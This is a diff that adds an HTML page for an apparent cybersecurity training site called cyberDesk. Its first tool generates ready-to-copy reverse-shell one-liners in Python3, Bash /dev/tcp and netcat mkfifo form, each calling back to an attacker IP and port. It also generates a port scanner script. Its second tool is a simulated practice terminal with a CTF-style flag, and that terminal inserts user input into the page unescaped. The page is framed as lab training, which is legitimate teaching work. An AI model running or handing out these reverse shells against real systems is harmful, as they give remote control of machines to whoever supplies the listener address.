@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>cyberDesk | Lab Tools & Terminal</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    body {
+      background-color: #070b14;
+      color: #e2e8f0;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+    .glass-card {
+      background: rgba(15, 23, 42, 0.75);
+      backdrop-filter: blur(12px);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+    }
+    .terminal-font {
+      font-family: 'Courier New', Courier, monospace;
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col">
+
+  <!-- Navbar -->
+  <nav class="glass-card sticky top-0 z-50 px-6 py-4 flex justify-between items-center border-b border-slate-800">
+    <a href="index.html" class="flex items-center space-x-2">
+      <span class="text-2xl">🛡️</span>
+      <span class="text-2xl font-bold text-white">cyber<span class="text-emerald-400">Desk</span></span>
+    </a>
+    <div class="flex space-x-4 text-sm">
+      <a href="index.html" class="text-slate-300 hover:text-emerald-400">← Back to Dashboard</a>
+    </div>
+  </nav>
+
+  <main class="max-w-6xl mx-auto px-6 py-10 space-y-12 w-full">
+
+    <!-- TOOL 1: Python Payload & Script Generator -->
+    <section id="payload-gen" class="glass-card p-6 md:p-8 rounded-2xl border-t-4 border-t-amber-400">
+      <div class="mb-6">
+        <span class="text-xs bg-amber-500/20 text-amber-300 px-2.5 py-1 rounded">Authorized Lab Tool</span>
+        <h2 class="text-2xl font-bold text-white mt-2">🐍 Python Payload & Recon Script Generator</h2>
+        <p class="text-slate-400 text-sm">Enter your Attacker IP (LHOST) and Port (LPORT) to generate instant lab scripts.</p>
+      </div>
+
+      <div class="grid grid-cols-1 md:grid-cols-3 gap-4 mb-6">
+        <div>
+          <label class="block text-xs text-slate-400 mb-1">LHOST (Your Kali/VPN IP)</label>
+          <input type="text" id="lhost" value="10.10.14.5" class="w-full bg-slate-900 border border-slate-700 rounded-lg px-4 py-2 text-emerald-400 focus:outline-none focus:border-amber-400">
+        </div>
+        <div>
+          <label class="block text-xs text-slate-400 mb-1">LPORT (Listening Port)</label>
+          <input type="text" id="lport" value="4444" class="w-full bg-slate-900 border border-slate-700 rounded-lg px-4 py-2 text-emerald-400 focus:outline-none focus:border-amber-400">
+        </div>
+        <div>
+          <label class="block text-xs text-slate-400 mb-1">Payload / Script Type</label>
+          <select id="scriptType" onchange="generateScript()" class="w-full bg-slate-900 border border-slate-700 rounded-lg px-4 py-2 text-white focus:outline-none focus:border-amber-400">
+            <option value="python_rev">Python3 Reverse Shell</option>
+            <option value="bash_rev">Bash TCP Reverse Shell</option>
+            <option value="nc_rev">Netcat (nc -e) Reverse Shell</option>
+            <option value="py_scanner">Python Automated Port Scanner</option>
+          </select>
+        </div>
+      </div>
+
+      <button onclick="generateScript()" class="bg-amber-500 hover:bg-amber-600 text-slate-950 font-bold px-5 py-2 rounded-lg text-sm mb-4 transition">
+        ⚡ Generate Script
+      </button>
+
+      <div class="relative bg-slate-950 border border-slate-800 rounded-xl p-4">
+        <button onclick="copyScript()" id="copyBtn" class="absolute top-3 right-3 bg-slate-800 hover:bg-slate-700 text-xs text-slate-300 px-3 py-1 rounded">
+          Copy
+        </button>
+        <pre id="scriptOutput" class="terminal-font text-sm text-emerald-400 overflow-x-auto whitespace-pre-wrap"></pre>
+      </div>
+    </section>
+
+    <!-- TOOL 2: Interactive Practice Terminal -->
+    <section id="terminal" class="glass-card p-6 md:p-8 rounded-2xl border-t-4 border-t-emerald-400">
+      <div class="mb-4 flex justify-between items-center">
+        <div>
+          <h2 class="text-2xl font-bold text-white">💻 Interactive Linux & Recon Terminal</h2>
+          <p class="text-slate-400 text-sm">Type commands like <code class="text-emerald-400">help</code>, <code class="text-emerald-400">ls</code>, <code class="text-emerald-400">whoami</code>, <code class="text-emerald-400">cat flag.txt</code>, or <code class="text-emerald-400">nmap</code></p>
+        </div>
+        <button onclick="clearTerminal()" class="text-xs bg-slate-800 hover:bg-slate-700 px-3 py-1.5 rounded text-slate-300">Clear</button>
+      </div>
+
+      <div id="termWindow" onclick="document.getElementById('termInput').focus()" class="bg-black border border-slate-800 rounded-xl p-4 h-80 overflow-y-auto terminal-font text-sm cursor-text">
+        <div class="text-slate-400 mb-2">Welcome to cyberDesk Simulated Shell v1.0. Type <span class="text-emerald-400">'help'</span> for available commands.</div>
+        <div id="termHistory" class="space-y-1"></div>
+        <div class="flex items-center mt-2">
+          <span class="text-emerald-400 mr-2">student@cyberdesk:~$</span>
+          <input type="text" id="termInput" onkeydown="handleCommand(event)" autocomplete="off" class="bg-transparent text-white w-full focus:outline-none">
+        </div>
+      </div>
+    </section>
+
+  </main>
+
+  <script>
+    // --- PAYLOAD & SCRIPT GENERATOR LOGIC ---
+    function generateScript() {
+      const ip = document.getElementById("lhost").value.trim() || "10.10.14.5";
+      const port = document.getElementById("lport").value.trim() || "4444";
+      const type = document.getElementById("scriptType").value;
+      const output = document.getElementById("scriptOutput");
+
+      const templates = {
+        python_rev: `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${port}));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/bash")'`,
+        bash_rev: `bash -i >& /dev/tcp/${ip}/${port} 0>&1`,
+        nc_rev: `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${port} >/tmp/f`,
+        py_scanner: `import socket\n\ntarget = "${ip}"\nports = [21, 22, 80, 443, 445, 8080]\n\nprint(f"[*] Scanning {target}...")\nfor port in ports:\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.settimeout(0.5)\n    if s.connect_ex((target, port)) == 0:\n        print(f"[+] Port {port} is OPEN")\n    s.close()`
+      };
+
+      output.textContent = templates[type];
+    }
+
+    function copyScript() {
+      const text = document.getElementById("scriptOutput").textContent;
+      navigator.clipboard.writeText(text);
+      const btn = document.getElementById("copyBtn");
+      btn.textContent = "Copied!";
+      setTimeout(() => btn.textContent = "Copy", 1500);
+    }
+
+    // Initialize default script on page load
+    generateScript();
+
+    // --- INTERACTIVE TERMINAL LOGIC ---
+    const files = {
+      "readme.txt": "Welcome to cyberDesk Linux Lab! Find the hidden flag in this directory.",
+      "notes.md": "Tip: Use 'ls -la' to see hidden files starting with a dot (.)",
+      ".secret_flag.txt": "CD{l1nux_cl1_m4st3r_2026}"
+    };
+
+    function handleCommand(e) {
+      if (e.key === "Enter") {
+        const input = document.getElementById("termInput");
+        const cmd = input.value.trim();
+        const history = document.getElementById("termHistory");
+
+        if (cmd) {
+          const cmdLine = document.createElement("div");
+          cmdLine.innerHTML = `<span class="text-emerald-400">student@cyberdesk:~$</span> <span class="text-white">${cmd}</span>`;
+          history.appendChild(cmdLine);
+
+          const response = document.createElement("div");
+          response.className = "text-slate-300 mb-2 whitespace-pre-wrap";
+
+          if (cmd === "help") {
+            response.textContent = "Available commands: help, ls, ls -la, whoami, pwd, cat <filename>, nmap <ip>, clear";
+          } else if (cmd === "ls") {
+            response.textContent = "readme.txt   notes.md";
+          } else if (cmd === "ls -la" || cmd === "ls -a") {
+            response.textContent = "drwxr-xr-x  .   ..\n-rw-r--r--  readme.txt\n-rw-r--r--  notes.md\n-rw-------  .secret_flag.txt";
+          } else if (cmd === "whoami") {
+            response.textContent = "student";
+          } else if (cmd === "pwd") {
+            response.textContent = "/home/student/labs";
+          } else if (cmd.startsWith("cat ")) {
+            const fileName = cmd.replace("cat ", "").trim();
+            response.textContent = files[fileName] ? files[fileName] : `cat: ${fileName}: No such file or directory`;
+          } else if (cmd.startsWith("nmap")) {
+            response.textContent = "Starting Nmap 7.94 scan...\nPORT     STATE SERVICE\n22/tcp   open  ssh\n80/tcp   open  http\n443/tcp  open  https\nNmap done: 1 IP address (1 host up) scanned in 1.12 seconds";
+          } else if (cmd === "clear") {
+            history.innerHTML = "";
+            input.value = "";
+            return;
+          } else {
+            response.textContent = `bash: ${cmd}: command not found. Type 'help' for commands.`;
+          }
+
+          history.appendChild(response);
+        }
+
+        input.value = "";
+        const termWindow = document.getElementById("termWindow");
+        termWindow.scrollTop = termWindow.scrollHeight;
+      }
+    }
+
+    function clearTerminal() {
+      document.getElementById("termHistory").innerHTML = "";
+    }
+  </script>
+</body>
+</html>
